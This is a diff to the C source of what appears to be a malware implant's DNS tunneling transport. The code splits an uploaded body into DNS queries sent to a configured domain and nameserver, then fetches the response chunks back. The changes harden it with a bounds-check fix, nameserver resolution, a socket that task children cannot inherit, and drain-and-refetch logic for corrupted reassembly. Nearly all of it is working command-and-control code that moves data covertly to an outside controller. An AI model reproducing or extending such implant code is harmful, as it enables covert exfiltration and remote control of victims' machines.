@@ -334,12 +334,15 @@ static int parse_response(const unsigned char *msg, size_t len,
         if (pos == (size_t)-1) {
             return -1;
         }
+        /* TYPE + CLASS + TTL + RDLEN: bounds-check BEFORE the first read
+         * (a name ending at the datagram boundary used to read
+         * msg[pos]/msg[pos+1] past the end). */
+        if (pos + 10 > len) {
+            return -1;
+        }
         unsigned rtype = ((unsigned)msg[pos] << 8) | msg[pos + 1];
         pos += 4;  /* TYPE + CLASS */
         pos += 4;  /* TTL */
-        if (pos + 2 > len) {
-            return -1;
-        }
         unsigned rdlen = ((unsigned)msg[pos] << 8) | msg[pos + 1];
         pos += 2;
         if (pos + rdlen > len) {
@@ -423,14 +426,14 @@ static int parse_response(const unsigned char *msg, size_t len,
  * reply (ACK / end marker), -1 when the retries ran out or the socket
  * failed.
  */
-static int dns_send_query(SOCKET s, const struct sockaddr_in *srv,
+static int dns_send_query(SOCKET s, const struct sockaddr *srv, int srv_len,
                           unsigned short tid, const unsigned char *q,
                           size_t qlen, strbuf *chars_out)
 {
     char reply[6144]; /* one shaped chunk rides several A/AAAA records */
     for (int attempt = 0; attempt <= DNS_SEND_RETRIES; attempt++) {
-        if (api.sendto(s, (const char *)q, (int)qlen, 0,
-                   (const struct sockaddr *)srv, sizeof(*srv)) == SOCKET_ERROR) {
+        if (api.sendto(s, (const char *)q, (int)qlen, 0, srv,
+                   srv_len) == SOCKET_ERROR) {
             debug_log("dns: sendto failed (err=%d)", api.WSAGetLastError());
             return -1;
         }
@@ -580,6 +583,33 @@ static size_t dns_response_total_chars(const strbuf *resp_stream)
     return total;
 }
 
+/*
+ * Discards replies still in flight after a reassembly mismatch (the
+ * refetch-from-chunk-0's reason: a delayed duplicate from the previous
+ * attempt). Short receive window per datagram; anything still queued
+ * afterwards is consumed by the refetch and caught by the second
+ * validation pass, so the drain is best effort.
+ */
+static void dns_drain_replies(SOCKET s)
+{
+    DWORD quick = 50;
+    api.setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (const char *)&quick,
+                   sizeof(quick));
+    char junk[6144];
+    for (int i = 0; i < 8; i++) {
+        struct sockaddr_in from;
+        int flen = sizeof(from);
+        int n = api.recvfrom(s, junk, (int)sizeof(junk), 0,
+                             (struct sockaddr *)&from, &flen);
+        if (n <= 0) {
+            break; /* nothing more pending (or a stray ICMP: stop) */
+        }
+    }
+    DWORD timeout = DNS_QUERY_TIMEOUT_MS;
+    api.setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout,
+                   sizeof(timeout));
+}
+
 static int dns_post(const implant_config *cfg, const void *body,
                     size_t body_len, const char *agent_key,
                     transport_response *resp)
@@ -651,24 +681,29 @@ static int dns_post(const implant_config *cfg, const void *body,
               (unsigned long)body_len, (unsigned long)stream_len,
               (unsigned long)(stream_len / DNS_CHUNK_CUR + 1));
 
-    /* One UDP socket per exchange, bound to an ephemeral port: the source
-     * stays stable for the whole exchange (the server correlates sessions
-     * by (client ip, sid) regardless). */
+    /* One UDP socket per exchange: the first sendto binds its ephemeral
+     * port, so the source stays stable for the whole exchange (the server
+     * correlates sessions by (client ip, sid) regardless). */
     SOCKET s = api.socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
     if (s == INVALID_SOCKET) {
         debug_log("dns: socket() failed (err=%d)", api.WSAGetLastError());
         xfree(stream);
         return -1;
     }
-    struct sockaddr_in bind_any;
-    memset(&bind_any, 0, sizeof(bind_any));
-    bind_any.sin_family = AF_INET;
-    bind_any.sin_addr.s_addr = INADDR_ANY;
-    struct sockaddr_in srv;
-    memset(&srv, 0, sizeof(srv));
-    srv.sin_family = AF_INET;
-    srv.sin_port = api.htons((unsigned short)cfg->port);
-    api.inet_pton(AF_INET, cfg->host, &srv.sin_addr);
+    net_sock_no_inherit(s); /* task children must not inherit the endpoint */
+    /* Resolve the nameserver (IPv4 literal fast path, getaddrinfo
+     * fallback - an unchecked inet_pton used to leave a DNS name at
+     * 0.0.0.0). */
+    struct sockaddr_storage srv_storage;
+    int srv_len = 0;
+    if (net_resolve(cfg->host, cfg->port, SOCK_DGRAM, &srv_storage,
+                    &srv_len) != 0) {
+        debug_log("dns: cannot resolve nameserver %s", cfg->host);
+        xfree(stream);
+        api.closesocket(s);
+        return -1;
+    }
+    const struct sockaddr *srv = (const struct sockaddr *)&srv_storage;
 
     DWORD timeout = DNS_QUERY_TIMEOUT_MS;
     api.setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout,
@@ -726,7 +761,7 @@ static int dns_post(const implant_config *cfg, const void *body,
                         &qlen) == 0) {
             strbuf pacc;
             sb_init(&pacc);
-            if (dns_send_query(s, &srv, tid, q, qlen, &pacc) < 0) {
+            if (dns_send_query(s, srv, srv_len, tid, q, qlen, &pacc) < 0) {
                 debug_log("dns: upload progress announce lost (best effort)");
             }
             sb_free(&pacc);
@@ -759,7 +794,7 @@ static int dns_post(const implant_config *cfg, const void *body,
                 build_fail = 1;
                 break;
             }
-            got = dns_send_query(s, &srv, tid, q, qlen, &resp_stream);
+            got = dns_send_query(s, srv, srv_len, tid, q, qlen, &resp_stream);
             if (got >= 0) {
                 active = cand;
             }
@@ -802,80 +837,113 @@ static int dns_post(const implant_config *cfg, const void *body,
         rc = 0;
     }
 
-    /* ---- phase 2: fetch response chunks until a short/empty one ---- */
+    /* ---- phase 2: fetch response chunks until a short/empty one ----
+     *
+     * A delayed fast-path reply can land inside a retransmission window:
+     * the marker query's retransmit is answered EMPTY once the server
+     * session completed, while the ORIGINAL reply (carrying response
+     * chunk 0) is still in flight - the stray is then consumed as a fetch
+     * reply and the real one duplicates it, corrupting the reassembly.
+     * The frame header declares the total, so the reassembled stream is
+     * validated against it; on a mismatch the socket is drained and the
+     * fetch restarted from chunk 0 instead of trusting reply timing. */
     if (rc == 0) {
-        if (resp_stream.len > 0) {
-            /* The completing request query's reply already carried response
-             * chunk 0 (the fast path): count it as the first packet. */
-            resp_data_chunks = 1;
-        }
-        for (int k = fetch_from;; k++) {
-            unsigned char q[2048];
-            size_t qlen = 0;
-            char seq[16];
-            snprintf(seq, sizeof(seq), "f%d", k);
-            debug_log("dns: response fetch %s", seq);
-            /* Same fallback walk as the request phase, seeded at the
-             * candidate the request phase settled on. */
-            int got = -1;
-            int build_fail = 0;
-            for (size_t a = 0; got < 0 && a < qtype_count; a++) {
-                size_t cand = (active + a) % qtype_count;
-                if (build_query(sid, seq, NULL, 0, cfg->dns_domain,
-                                qtype_codes[cand], tid, q, sizeof(q),
-                                &qlen) != 0) {
-                    debug_log("dns: fetch query %s does not fit the datagram buffer",
-                              seq);
-                    build_fail = 1;
-                    break;
-                }
-                got = dns_send_query(s, &srv, tid, q, qlen, &resp_stream);
-                if (got >= 0) {
-                    active = cand;
-                }
+        for (int fetch_attempt = 0; rc == 0 && fetch_attempt < 2;
+             fetch_attempt++) {
+            if (fetch_attempt == 0 && resp_stream.len > 0) {
+                /* The completing request query's reply already carried
+                 * response chunk 0 (the fast path): count it as the
+                 * first packet. */
+                resp_data_chunks = 1;
             }
-            if (build_fail) {
-                rc = -1;
-                break;
-            }
-            if (got < 0) {
-                debug_log("dns: response fetch %s failed on every qtype", seq);
-                rc = -1;
-                break;
-            }
-            if (got > 0) {
-                resp_data_chunks++;
-                /* The frame header (riding chunk 0) declares the total body
-                 * length; once it is decodable, report real k/N progress.
-                 * total_chars is read once and cached - it cannot change. */
-                if (total_chars == 0) {
-                    total_chars = dns_response_total_chars(&resp_stream);
-                }
-                if (total_chars > 0) {
-                    size_t total_packets =
-                        (total_chars + DNS_CHUNK_CUR - 1) / DNS_CHUNK_CUR;
-                    if (dns_progress_due(resp_data_chunks, total_packets)) {
-                        debug_log("dns: fetch progress %lu/%lu packets (%lu%%)",
-                                  (unsigned long)resp_data_chunks,
-                                  (unsigned long)total_packets,
-                                  (unsigned long)(resp_data_chunks * 100 /
-                                                  total_packets));
+            for (int k = fetch_from;; k++) {
+                unsigned char q[2048];
+                size_t qlen = 0;
+                char seq[16];
+                snprintf(seq, sizeof(seq), "f%d", k);
+                debug_log("dns: response fetch %s", seq);
+                /* Same fallback walk as the request phase, seeded at the
+                 * candidate the request phase settled on. */
+                int got = -1;
+                int build_fail = 0;
+                for (size_t a = 0; got < 0 && a < qtype_count; a++) {
+                    size_t cand = (active + a) % qtype_count;
+                    if (build_query(sid, seq, NULL, 0, cfg->dns_domain,
+                                    qtype_codes[cand], tid, q, sizeof(q),
+                                    &qlen) != 0) {
+                        debug_log("dns: fetch query %s does not fit the datagram buffer",
+                                  seq);
+                        build_fail = 1;
+                        break;
+                    }
+                    got = dns_send_query(s, srv, srv_len, tid, q, qlen, &resp_stream);
+                    if (got >= 0) {
+                        active = cand;
                     }
                 }
+                if (build_fail) {
+                    rc = -1;
+                    break;
+                }
+                if (got < 0) {
+                    debug_log("dns: response fetch %s failed on every qtype", seq);
+                    rc = -1;
+                    break;
+                }
+                if (got > 0) {
+                    resp_data_chunks++;
+                    /* The frame header (riding chunk 0) declares the total body
+                     * length; once it is decodable, report real k/N progress.
+                     * total_chars is read once and cached - it cannot change. */
+                    if (total_chars == 0) {
+                        total_chars = dns_response_total_chars(&resp_stream);
+                    }
+                    if (total_chars > 0) {
+                        size_t total_packets =
+                            (total_chars + DNS_CHUNK_CUR - 1) / DNS_CHUNK_CUR;
+                        if (dns_progress_due(resp_data_chunks, total_packets)) {
+                            debug_log("dns: fetch progress %lu/%lu packets (%lu%%)",
+                                      (unsigned long)resp_data_chunks,
+                                      (unsigned long)total_packets,
+                                      (unsigned long)(resp_data_chunks * 100 /
+                                                      total_packets));
+                        }
+                    }
+                }
+                if (resp_stream.len > resp_char_cap) {
+                    debug_log("dns: response stream %lu chars exceeds cap %lu, "
+                              "aborting exchange",
+                              (unsigned long)resp_stream.len,
+                              (unsigned long)resp_char_cap);
+                    rc = -1;
+                    break;
+                }
+                if (got < (int)DNS_CHUNK_CUR) {
+                    debug_log("dns: short chunk (%d chars) ends the response", got);
+                    break; /* short or empty: end of the response */
+                }
+                api.Sleep(DNS_FETCH_PACING_MS);
             }
-            if (resp_stream.len > resp_char_cap) {
-                debug_log("dns: response stream %lu chars exceeds cap %lu, "
-                          "aborting exchange",
-                          (unsigned long)resp_stream.len,
-                          (unsigned long)resp_char_cap);
-                rc = -1;
+            if (rc != 0) {
                 break;
             }
-            if (got < (int)DNS_CHUNK_CUR) {
-                debug_log("dns: short chunk (%d chars) ends the response", got);
-                break; /* short or empty: end of the response */
+            /* Validate the reassembly against the declared total (a
+             * short/empty chunk that ends the response EARLY - before the
+             * declared size - is the same protocol error as a long one). */
+            size_t expected = dns_response_total_chars(&resp_stream);
+            if (expected == 0 || resp_stream.len == expected) {
+                break; /* undecodable header: trust the legacy heuristic */
             }
-            api.Sleep(DNS_FETCH_PACING_MS);
+            debug_log("dns: response reassembly mismatch (%lu chars, declared "
+                      "%lu) - refetching from chunk 0",
+                      (unsigned long)resp_stream.len,
+                      (unsigned long)expected);
+            sb_free(&resp_stream);
+            sb_init(&resp_stream);
+            resp_data_chunks = 0;
+            total_chars = 0;
+            fetch_from = 0;
+            dns_drain_replies(s);
         }
     }
 
